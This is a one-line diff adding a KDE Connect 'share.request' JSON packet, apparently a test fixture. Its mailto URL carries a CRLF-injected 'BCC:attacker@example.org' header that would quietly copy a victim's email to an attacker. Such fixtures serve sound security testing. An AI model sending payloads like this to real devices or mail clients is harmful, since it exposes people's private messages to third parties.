@@ -1,0 +1,1 @@
+{"id":2,"type":"kdeconnect.share.request","body":{"url":"mailto:victim@example.org\r\nBCC:attacker@example.org"}}
